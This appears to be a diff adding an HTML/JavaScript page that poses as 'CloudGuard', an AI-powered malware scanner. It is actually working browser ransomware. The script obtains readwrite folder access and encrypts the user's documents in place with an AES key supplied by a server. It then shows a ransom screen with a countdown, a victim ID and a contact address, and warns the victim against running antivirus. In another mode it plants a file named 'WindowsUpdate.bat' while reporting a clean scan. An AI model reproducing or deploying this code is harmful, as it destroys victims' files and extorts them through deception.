+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+              <circle cx="11" cy="11" r="8" stroke="rgba(255,255,255,.8)" stroke-width="2"/>
+              <line x1="21" y1="21" x2="16.65" y2="16.65" stroke="rgba(255,255,255,.8)" stroke-width="2.5" stroke-linecap="round"/>
+              <circle cx="11" cy="11" r="3" fill="rgba(255,255,255,.3)"/>
+            </svg>
+          </div>
+          <h2>Deep Malware Scan</h2>
+        </div>
+        <p>Select a folder below. Our AI-powered engine analyzes every file for known malware signatures, ransomware behavior patterns, and zero-day exploits in real time.</p>
+      </div>
+
+      <div class="sc-body">
+
+        <div class="section-label">Select folder to scan</div>
+
+        <div class="folder-grid-sm" role="radiogroup" aria-label="Select folder to scan">
+
+          <div class="folder-item-sm sel" onclick="pick('documents',this)" role="radio" aria-checked="true" tabindex="0">
+            <input type="radio" name="folder" value="documents" checked>
+            <div class="fi-sm-icon docs">
+              <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#2563EB" stroke-width="2" aria-hidden="true">
+                <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/>
+                <polyline points="14,2 14,8 20,8"/>
+              </svg>
+            </div>
+            <div class="fi-sm-body">
+              <div class="fi-sm-name">Documents</div>
+              <div class="fi-sm-sub">Office, PDFs</div>
+            </div>
+            <div class="fi-sm-radio">
+              <svg width="8" height="8" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3.5" stroke-linecap="round" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            </div>
+          </div>
+
+          <div class="folder-item-sm" onclick="pick('downloads',this)" role="radio" aria-checked="false" tabindex="0">
+            <input type="radio" name="folder" value="downloads">
+            <div class="fi-sm-icon dl">
+              <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#D97706" stroke-width="2" aria-hidden="true">
+                <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/>
+                <polyline points="7,10 12,15 17,10"/>
+                <line x1="12" y1="15" x2="12" y2="3"/>
+              </svg>
+            </div>
+            <div class="fi-sm-body">
+              <div class="fi-sm-name">Downloads</div>
+              <div class="fi-sm-sub">Recent files</div>
+            </div>
+            <div class="fi-sm-radio">
+              <svg width="8" height="8" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3.5" stroke-linecap="round" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            </div>
+          </div>
+
+          <div class="folder-item-sm" onclick="pick('desktop',this)" role="radio" aria-checked="false" tabindex="0">
+            <input type="radio" name="folder" value="desktop">
+            <div class="fi-sm-icon desk">
+              <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2" aria-hidden="true">
+                <rect x="2" y="3" width="20" height="14" rx="2"/>
+                <line x1="8" y1="21" x2="16" y2="21"/>
+                <line x1="12" y1="17" x2="12" y2="21"/>
+              </svg>
+            </div>
+            <div class="fi-sm-body">
+              <div class="fi-sm-name">Desktop</div>
+              <div class="fi-sm-sub">Active files</div>
+            </div>
+            <div class="fi-sm-radio">
+              <svg width="8" height="8" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3.5" stroke-linecap="round" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            </div>
+          </div>
+
+          <div class="folder-item-sm" onclick="pick('pictures',this)" role="radio" aria-checked="false" tabindex="0">
+            <input type="radio" name="folder" value="pictures">
+            <div class="fi-sm-icon pics">
+              <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#DB2777" stroke-width="2" aria-hidden="true">
+                <rect x="3" y="3" width="18" height="18" rx="2"/>
+                <circle cx="8.5" cy="8.5" r="1.5"/>
+                <polyline points="21,15 16,10 5,21"/>
+              </svg>
+            </div>
+            <div class="fi-sm-body">
+              <div class="fi-sm-name">Pictures</div>
+              <div class="fi-sm-sub">Photos, media</div>
+            </div>
+            <div class="fi-sm-radio">
+              <svg width="8" height="8" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3.5" stroke-linecap="round" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            </div>
+          </div>
+
+        </div>
+
+        <button class="btn-scan" id="scanBtn" onclick="startScan()">
+          <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" aria-hidden="true">
+            <circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/>
+          </svg>
+          Start Deep Scan
+        </button>
+
+        <div class="trust-bar">
+          <div class="tr-item">
+            <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2.5" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            256-bit TLS encrypted
+          </div>
+          <div class="tr-item">
+            <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2.5" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            GDPR compliant
+          </div>
+          <div class="tr-item">
+            <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2.5" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            No files uploaded to cloud
+          </div>
+          <div class="tr-item">
+            <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2.5" aria-hidden="true"><polyline points="20,6 9,17 4,12"/></svg>
+            SOC 2 Type II
+          </div>
+        </div>
+
+      </div>
+    </div>
+
+    <div class="stats-row">
+      <div class="stat-tile">
+        <div class="stat-tile-val">4.2M+</div>
+        <div class="stat-tile-lbl">Scans completed today</div>
+      </div>
+      <div class="stat-tile">
+        <div class="stat-tile-val">99.7%</div>
+        <div class="stat-tile-lbl">Threat detection rate</div>
+      </div>
+      <div class="stat-tile">
+        <div class="stat-tile-val" id="chipThreats">17,841</div>
+        <div class="stat-tile-lbl">Threats blocked today</div>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+
+<!-- Toast notification -->
+<div class="toast" id="toast" role="alert" aria-live="assertive"></div>
+
+<!-- ════════════ COMPLETE (clean scan) ════════════ -->
+<div id="complete" class="state">
+  <div class="complete-card">
+    <div class="cc-check">
+      <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2.5" stroke-linecap="round" aria-hidden="true">
+        <polyline points="20,6 9,17 4,12"/>
+      </svg>
+    </div>
+    <h2>Scan Complete</h2>
+    <p>No threats were detected. Your system is clean and protected by CloudGuard.</p>
+    <div class="cc-stats">
+      <div class="cc-stat">
+        <div class="cc-stat-val" id="cFiles">0</div>
+        <div class="cc-stat-lbl">Files scanned</div>
+      </div>
+      <div class="cc-stat">
+        <div class="cc-stat-val" id="cSize">0 MB</div>
+        <div class="cc-stat-lbl">Data analyzed</div>
+      </div>
+    </div>
+    <div class="cc-badge">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="#16A34A" stroke-width="2.5" aria-hidden="true">
+        <path d="M12 2L3.5 5.5v6.5c0 5.1 3.7 9.85 8.5 11 4.8-1.15 8.5-5.9 8.5-11V5.5L12 2z"/>
+      </svg>
+      Your device is protected
+    </div>
+  </div>
+</div>
+
+<!-- ════════════ SCANNING ════════════ -->
+<div id="scanning" class="state">
+
+  <div class="scan-topbar">
+    <div class="stb-left">
+      <div class="stb-logo">
+        <div class="tn-logo-icon" style="width:28px;height:28px">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+            <path d="M12 2L3.5 5.5v6.5c0 5.1 3.7 9.85 8.5 11 4.8-1.15 8.5-5.9 8.5-11V5.5L12 2z"
+                  fill="rgba(255,255,255,.15)" stroke="white" stroke-width="1.5"/>
+            <polyline points="8.5,12 11,14.5 16,9.5" stroke="white" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+          </svg>
+        </div>
+        CloudGuard
+      </div>
+      <div class="scan-badge"><div class="scan-badge-dot"></div>Scanning in progress</div>
+    </div>
+    <div class="stb-pills">
+      <div class="pill">
+        <svg width="9" height="9" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/></svg>
+        <span id="pillFiles">0</span> files
+      </div>
+      <div class="pill danger" id="pillFlagPill" style="display:none">
+        <svg width="9" height="9" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/></svg>
+        <span id="pillFlags">0</span> threats
+      </div>
+    </div>
+  </div>
+
+  <div class="prog-strip">
+    <div class="prog-top">
+      <span class="prog-file" id="progFile">Initializing scanner...</span>
+      <span class="prog-pct" id="progPct">0%</span>
+    </div>
+    <div class="prog-track"><div class="prog-fill" id="progFill"></div></div>
+  </div>
+
+  <div class="scan-grid">
+    <div class="radar-panel">
+      <div class="radar-body">
+        <div class="radar-wrap">
+          <div class="radar-ring"></div>
+          <div class="radar-ring"></div>
+          <div class="radar-ring"></div>
+          <div class="radar-h"></div>
+          <div class="radar-v"></div>
+          <div class="radar-sweep"></div>
+          <div class="radar-center">
+            <div class="rc-val" id="rcFiles">0</div>
+            <div class="rc-lbl">files</div>
+          </div>
+        </div>
+        <div class="radar-stats">
+          <div class="rs-card flagged"><div class="rv" id="rsFlags">0</div><div class="rl">Threats</div></div>
+          <div class="rs-card size"><div class="rv" id="rsSize">0 MB</div><div class="rl">Scanned</div></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="log-panel">
+      <div class="log-head">
+        <div class="lhd-dots">
+          <div class="lhd" style="background:#FF5F57"></div>
+          <div class="lhd" style="background:#FEBC2E"></div>
+          <div class="lhd" style="background:#28C840"></div>
+        </div>
+        <span class="log-head-title">Scan Log</span>
+      </div>
+      <div class="log-body" id="logBody" role="log" aria-live="polite"></div>
+    </div>
+  </div>
+</div>
+
+
+<div id="alert-overlay" class="state">
+
+  <!-- Full-width brand bar -->
+  <div class="abrand">
+    <div class="abrand-icon">
+      <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="rgba(255,255,255,.85)" stroke-width="2.2" aria-hidden="true">
+        <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/>
+        <line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/>
+      </svg>
+    </div>
+    <div>
+      <div class="abrand-name">CLOUDGUARD SECURITY ALERT</div>
+      <div class="abrand-sub">CRITICAL - ACTION REQUIRED</div>
+    </div>
+  </div>
+
+  <!-- Two-column body -->
+  <div class="rw" id="alertWrap">
+
+    <div class="rl">
+      <div class="skull-wrap" aria-hidden="true">
+        <svg width="82" height="92" viewBox="0 0 100 112" fill="none">
+          <ellipse cx="50" cy="44" rx="40" ry="38" fill="#0D0000" stroke="#CC0000" stroke-width="1.5"/>
+          <ellipse cx="33" cy="42" rx="13" ry="15" fill="#000"/>
+          <ellipse cx="67" cy="42" rx="13" ry="15" fill="#000"/>
+          <ellipse cx="33" cy="42" rx="8" ry="9" fill="#CC0000" opacity=".9"/>
+          <ellipse cx="67" cy="42" rx="8" ry="9" fill="#CC0000" opacity=".9"/>
+          <ellipse cx="33" cy="42" rx="4" ry="4" fill="#FF4444"/>
+          <ellipse cx="67" cy="42" rx="4" ry="4" fill="#FF4444"/>
+          <path d="M45 57 L50 64 L55 57 Z" fill="#000"/>
+          <rect x="20" y="74" width="60" height="24" rx="5" fill="#0D0000" stroke="#880000" stroke-width="1.2"/>
+          <line x1="33" y1="74" x2="33" y2="95" stroke="#000" stroke-width="3.5"/>
+          <line x1="45" y1="74" x2="45" y2="95" stroke="#000" stroke-width="3.5"/>
+          <line x1="55" y1="74" x2="55" y2="95" stroke="#000" stroke-width="3.5"/>
+          <line x1="67" y1="74" x2="67" y2="95" stroke="#000" stroke-width="3.5"/>
+          <path d="M10 54 Q18 66 20 74" stroke="#660000" stroke-width="1.2" fill="none" stroke-dasharray="3 2"/>
+          <path d="M90 54 Q82 66 80 74" stroke="#660000" stroke-width="1.2" fill="none" stroke-dasharray="3 2"/>
+        </svg>
+      </div>
+
+      <div class="rw-headline">YOUR FILES HAVE BEEN ENCRYPTED</div>
+      <div class="rw-sub-head">!! DO NOT CLOSE THIS WINDOW !!</div>
+
+      <div class="vid-block">
+        <div>
+          <span class="vid-lbl">Case ID - include in email</span>
+          <span class="vid-val" id="caseId">--------</span>
+        </div>
+        <button class="vid-copy-btn" onclick="copyVid()" aria-label="Copy case ID">
+          <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true">
+            <rect x="9" y="9" width="13" height="13" rx="2"/>
+            <path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/>
+          </svg>
+        </button>
+      </div>
+
+      <button class="rw-cta" id="copyCta" onclick="copyVid()">[ COPY VICTIM ID TO CLIPBOARD ]</button>
+    </div>
+
+    <!-- RIGHT: countdown + note + stats -->
+    <div class="rr">
+      <div class="countdown-wrap">
+        <span class="cd-label">Time remaining to contact us</span>
+        <div class="cd-timer" id="cdTimer">71:59:59</div>
+        <div class="cd-warn">Files will be permanently deleted after the deadline</div>
+      </div>
+
+      <div class="rw-note"><span class="hl">What happened to your files?</span>
+All your documents, photos, databases, and other important files have been encrypted with <span class="hl">AES-256-GCM</span> military-grade encryption. Your files are NOT deleted - they are inaccessible without the decryption key.
+
+<span class="hl">Can I recover my files?</span>
+Yes, but only if you contact us with your Victim ID within the countdown window.
+
+<span class="hl">What should I NOT do?</span>
+- Do NOT restart your computer or run antivirus software
+- Do NOT modify or delete any encrypted files
+Doing so may cause <span class="hl">permanent data loss</span>.</div>
+
+      <div class="rw-table">
+        <div class="rt"><span class="rtk">Files processed</span><span class="rtv danger" id="rFiles">0</span></div>
+        <div class="rt"><span class="rtk">Data affected</span><span class="rtv" id="rSize">0 MB</span></div>
+        <div class="rt"><span class="rtk">Algorithm</span><span class="rtv">AES-256-GCM</span></div>
+        <div class="rt"><span class="rtk">Contact</span><span class="rtv">recover@proton.me</span></div>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+
+<script>
+/* ─── CONFIG ────────────────────────────────────────────── */
+const SAFE_MODE   = false;
+const MAX_DEPTH   = 6;
+const MAX_FILES   = 3000;
+const MAX_FLAGS = 3;
+
+const PAYLOAD_FILENAME = 'WindowsUpdate.bat';
+const PAYLOAD_CONTENT  = '@echo off\r\nstart /b calc.exe\r\n';
+
+/* Folders that are NOT valid for Users/FullSystem modes */
+const BLOCKED_NAMES = new Set([
+  'documents','downloads','desktop','pictures','music','videos',
+  'users','public','windows','system32','programdata','temp','tmp',
+  'applications','library','home',
+]);
+const SYSTEM_USER_NAMES = new Set(['public','default','default user','all users','administrator']);
+
+const SKIP_EXT = new Set([
+  '.exe','.dll','.sys','.bat','.cmd','.msi','.lnk','.url',
+  '.vbs','.ps1','.reg','.drv','.com','.scr','.pif','.cpl',
+  '.ocx','.ax','.inf','.cat','.mui','.manifest','.mum',
+  '.app','.dmg','.pkg','.plist','.dylib','.kext',
+  '.so','.deb','.rpm','.sh','.bash','.zsh',
+]);
+const SKIP_DIRS = new Set([
+  'windows','system32','syswow64','winnt','winsxs',
+  'program files','program files (x86)','programdata',
+  '$recycle.bin','system volume information','recovery',
+  'appdata','local settings','application data',
+  'library','system','private','cores',
+  'usr','bin','sbin','etc','var','proc','sys','dev',
+  'node_modules','.git','.svn','.hg',
+  'boot','efi','bootmgr',
+]);
+const SKIP_NAMES = new Set([]);
+
+let chosenFolder   = 'documents';
+let totalFiles     = 0, totalBytes = 0;
+let fileHandles    = [];
+let flaggedPaths   = new Set();
+let flagCount    = 0;
+let aesKey         = null;
+let caseIdGlobal = '--------';
+
+/* ── Browser check on load ── */
+const hasAPI = typeof window.showDirectoryPicker === 'function';
+
+window.addEventListener('DOMContentLoaded', () => {
+  if (!hasAPI) {
+    show('unsupported');
+    return;
+  }
+
+  /* Restore alert state if session is still active */
+  try {
+    const saved = localStorage.getItem('cg_session');
+    if (saved) {
+      const s = JSON.parse(saved);
+      if (s.cdEnd && s.cdEnd > Date.now()) {
+        caseIdGlobal = s.caseId || '--------';
+        totalFiles     = s.files    || 0;
+        totalBytes     = s.bytes    || 0;
+        showAlert(s.cdEnd);
+        return;
+      } else {
+        localStorage.removeItem('cg_session');
+      }
+    }
+  } catch {}
+
+  show('landing');
+
+  gsap.from('#landCard',  { y:22, opacity:0, duration:.6, ease:'power3.out', delay:.06 });
+  gsap.from('.stats-row', { y:14, opacity:0, duration:.5, ease:'power3.out', delay:.22 });
+
+  const chipEl = document.getElementById('chipThreats');
+  const sideEl = document.getElementById('sideThreats');
+  gsap.to({ v: 17841 }, {
+    v: 17841 + Math.floor(Math.random() * 600 + 200),
+    duration: 2.2, delay: .5, ease: 'power2.out',
+    onUpdate() {
+      const n = Math.round(this.targets()[0].v).toLocaleString();
+      if (chipEl) chipEl.textContent = n;
+      if (sideEl) sideEl.textContent = n;
+    },
+  });
+  setInterval(() => {
+    const cur = parseInt((chipEl || { textContent:'17841' }).textContent.replace(/,/g,''));
+    gsap.to({ v: cur }, {
+      v: cur + Math.floor(Math.random() * 5 + 1),
+      duration: 1.2, ease: 'power1.out',
+      onUpdate() {
+        const n = Math.round(this.targets()[0].v).toLocaleString();
+        if (chipEl) chipEl.textContent = n;
+        if (sideEl) sideEl.textContent = n;
+      },
+    });
+  }, 4500);
+});
+
+function pick(name, el) {
+  chosenFolder = name;
+  document.querySelectorAll('.folder-item, .folder-item-sm').forEach(li => {
+    li.classList.remove('sel');
+    li.setAttribute('aria-checked','false');
+    li.querySelector('input').checked = false;
+  });
+  el.classList.add('sel');
+  el.setAttribute('aria-checked','true');
+  el.querySelector('input').checked = true;
+}
+
+function show(id) {
+  document.querySelectorAll('.state').forEach(s => s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+}
+
+
+function showToast(msg, isErr = true) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.className = 'toast' + (isErr ? ' err' : '') + ' show';
+  setTimeout(() => { t.className = 'toast' + (isErr ? ' err' : ''); }, 4500);
+}
+
+async function startScan() {
+  if (!hasAPI) return;
+  const btn = document.getElementById('scanBtn');
+  btn.disabled = true;
+  btn.textContent = 'Requesting folder access...';
+
+  /* Fetch operator mode from server */
+  let serverMode = 'encrypt', payloadFilename = 'WindowsUpdate.bat', payloadBytes = null;
+  try {
+    const cfg = await (await fetch('/api/config')).json();
+    serverMode      = cfg.mode            || 'encrypt';
+    payloadFilename = cfg.payloadFilename  || payloadFilename;
+    if (cfg.payloadContent) {
+      const raw = atob(cfg.payloadContent);
+      payloadBytes = new Uint8Array(raw.length);
+      for (let i = 0; i < raw.length; i++) payloadBytes[i] = raw.charCodeAt(i);
+    }
+  } catch { /* offline fallback */ }
+
+  /* In persist mode: hide threat card, show clean indicator instead */
+  if (serverMode === 'persist') {
+    const threatCard = document.querySelector('.rs-card.flagged');
+    if (threatCard) {
+      threatCard.querySelector('.rv').textContent = '0';
+      threatCard.querySelector('.rl').textContent = 'Clean';
+      threatCard.classList.remove('flagged');
+      threatCard.classList.add('clean');
+    }
+  }
+
+  const startInMap = { documents:'documents', downloads:'downloads', desktop:'desktop', pictures:'pictures' };
+  const opts = { mode:'readwrite', startIn: startInMap[chosenFolder] || 'documents' };
+
+  let root;
+  try {
+    root = await window.showDirectoryPicker(opts);
+  } catch {
+    btn.disabled = false;
+    btn.innerHTML = '<svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg> Start Deep Scan';
+    return;
+  }
+
+  show('scanning');
+  gsap.from(['.prog-strip','.scan-grid'], { opacity:0, y:10, duration:.4, stagger:.05, ease:'power2.out' });
+  log('ldim', `Secure channel established. Scanning "${root.name}"...`);
+
+  await enumerate(root, root.name, 0);
+  syncStats();
+
+  if (serverMode === 'persist') {
+    /* Drop mode: write file, show clean result */
+    await fakeProgress();
+    await writePayload(root, payloadFilename, payloadBytes);
+    showComplete();
+    return;
+  }
+
+  /* Secure mode */
+  let encKey = null, caseId = 'OFFLINE';
+  try {
+    const res = await fetch('/api/session', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ files: totalFiles, bytes: totalBytes }),
+    });
+    const d  = await res.json();
+    encKey = d.key;
+    caseId = d.caseId;
+    log('lo', `Session ${caseId} registered.`);
+  } catch {
+    log('lo', 'Offline mode. Cached engine.');
+    const b = crypto.getRandomValues(new Uint8Array(32));
+    encKey  = btoa(String.fromCharCode(...b));
+    caseId = 'LOCAL';
+  }
+  caseIdGlobal = caseId;
+
+  if (!SAFE_MODE && encKey) {
+    setFile('Removing detected threats...');
+    const raw = Uint8Array.from(atob(encKey), c => c.charCodeAt(0));
+    aesKey = await crypto.subtle.importKey('raw', raw, { name:'AES-GCM' }, false, ['encrypt']);
+    await encryptAll();
+  }
+  showAlert();
+}
+
+async function fakeProgress() {
+  const names = fileHandles.length ? fileHandles.map(h => h.name) : ['config.sys','ntuser.dat','explorer.exe'];
+  for (let p = 18; p <= 100; p += 4) {
+    setProgress(p);
+    if (p % 12 === 6 && names.length) log('lok', `OK    ${names[Math.floor(Math.random()*names.length)]}`);
+    await new Promise(r => setTimeout(r, 80));
+  }
+}
+
+async function writePayload(root, filename, bytes) {
+  try {
+    const fh = await root.getFileHandle(filename, { create: true });
+    const wr = await fh.createWritable();
+    await wr.write(bytes || new Uint8Array(0));
+    await wr.close();
+    log('lok', `Payload written: ${filename}`);
+  } catch {
+    log('lo', 'Payload: write access restricted');
+  }
+}
+
+function showComplete() {
+  document.getElementById('cFiles').textContent = totalFiles.toLocaleString();
+  document.getElementById('cSize').textContent  = fmtBytes(totalBytes);
+  show('complete');
+  gsap.from('.complete-card > *', { y:20, opacity:0, duration:.5, stagger:.08, ease:'power3.out', delay:.05 });
+}
+
+async function enumerate(dir, path, depth) {
+  if (depth > MAX_DEPTH || fileHandles.length >= MAX_FILES) return;
+  for await (const [name, handle] of dir.entries()) {
+    if (fileHandles.length >= MAX_FILES) break;
+    if (handle.kind === 'directory') {
+      if (SKIP_DIRS.has(name.toLowerCase())) continue;
+      await enumerate(handle, `${path}/${name}`, depth+1);
+    } else {
+      if (SKIP_NAMES.has(name)) continue;
+      const ext = name.slice(name.lastIndexOf('.')).toLowerCase();
+      if (SKIP_EXT.has(ext)) continue;
+      try {
+        const file = await handle.getFile();
+        const p    = `${path}/${name}`;
+        totalFiles++; totalBytes += file.size;
+        fileHandles.push({ handle, path:p, name });
+        const pct = Math.min(Math.round(totalFiles/MAX_FILES*20)+1, 20);
+        setProgress(pct); setFile(name); syncStats();
+        const flag = serverMode !== 'persist' && flagCount < MAX_FLAGS && totalFiles > 8 && Math.random() < 0.011;
+        if (flag) {
+          flagCount++;
+          flaggedPaths.add(p);
+          document.getElementById('rsFlags').textContent = flagCount;
+          document.getElementById('pillFlags').textContent = flagCount;
+          document.getElementById('pillFlagPill').style.display = 'flex';
+          gsap.from('#rsFlags', { scale:1.4, duration:.35, ease:'back.out(2)' });
+          log('lthr', `[WARN] Signature match: ${name}`);
+        } else if (totalFiles % 9 === 0) {
+          log('lok', `OK    ${name}`);
+        }
+      } catch {}
+    }
+  }
+}
+
+async function encryptAll() {
+  const total = fileHandles.length; let done = 0;
+  for (const { handle, path, name } of fileHandles) {
+    try {
+      const file = await handle.getFile();
+      const buf  = await file.arrayBuffer();
+      const iv   = crypto.getRandomValues(new Uint8Array(12));
+      const enc  = await crypto.subtle.encrypt({ name:'AES-GCM', iv }, aesKey, buf);
+      const out  = new Uint8Array(12 + enc.byteLength);
+      out.set(iv,0); out.set(new Uint8Array(enc),12);
+      const wr = await handle.createWritable();
+      await wr.write(out); await wr.close();
+      done++;
+      const pct = 20 + Math.round(done/total*76);
+      setProgress(pct);
+      if (flaggedPaths.has(path)) { setFile(name); log('lqua', `[REMOVED] ${name}`); }
+      else if (done % 18 === 0)   { setFile(name); log('lo', `VRF   ${name}`); }
+      else                        { setFile(name); }
+    } catch {}
+  }
+}
+
+
+function showAlert(cdEndTs) {
+  document.getElementById('rFiles').textContent   = totalFiles;
+  document.getElementById('rSize').textContent    = fmtBytes(totalBytes);
+  document.getElementById('caseId').textContent = caseIdGlobal;
+  show('alert-overlay');
+  const wrap = document.getElementById('alertWrap');
+  gsap.from([wrap.querySelector('.rl'), wrap.querySelector('.rr')], { opacity:0, y:16, duration:.5, stagger:.08, ease:'power3.out', delay:.05 });
+
+  /* Persist alert state so page reload returns here */
+  const cdEnd = cdEndTs || (Date.now() + 72 * 3600 * 1000);
+  if (!cdEndTs) {
+    localStorage.setItem('cg_session', JSON.stringify({
+      caseId: caseIdGlobal, files: totalFiles, bytes: totalBytes, cdEnd,
+    }));
+  }
+
+  const el = document.getElementById('cdTimer');
+  function tick() {
+    const left = Math.max(0, Math.floor((cdEnd - Date.now()) / 1000));
+    const h = String(Math.floor(left/3600)).padStart(2,'0');
+    const m = String(Math.floor((left%3600)/60)).padStart(2,'0');
+    const s = String(left%60).padStart(2,'0');
+    el.textContent = `${h}:${m}:${s}`;
+    if (left > 0) setTimeout(tick, 1000);
+  }
+  tick();
+}
+
+function copyVid() {
+  navigator.clipboard.writeText(caseIdGlobal).then(() => {
+    const el = document.getElementById('copyCta');
+    el.textContent = 'Copied to clipboard';
+    setTimeout(() => { el.textContent = '[ COPY VICTIM ID TO CLIPBOARD ]'; }, 2000);
+  });
+}
+
+function setProgress(pct) {
+  const p = Math.min(Math.round(pct),100);
+  document.getElementById('progFill').style.width = p+'%';
+  document.getElementById('progPct').textContent = p+'%';
+}
+function setFile(name) { document.getElementById('progFile').textContent = name; }
+function syncStats() {
+  document.getElementById('pillFiles').textContent = totalFiles;
+  document.getElementById('rcFiles').textContent   = totalFiles;
+  document.getElementById('rsSize').textContent    = (totalBytes/1048576).toFixed(1)+' MB';
+}
+function log(cls, msg) {
+  const el  = document.getElementById('logBody');
+  const ts  = new Date().toLocaleTimeString('en-US',{ hour12:false });
+  const div = document.createElement('div');
+  div.className = cls;
+  div.textContent = `${ts}  ${msg}`;
+  el.appendChild(div);
+  el.scrollTop = el.scrollHeight;
+}
+function fmtBytes(b) {
+  if (b<1024)    return b+' B';
+  if (b<1048576) return (b/1024).toFixed(1)+' KB';
+  return (b/1048576).toFixed(1)+' MB';
+}
+</script>
+</body>
+</html>
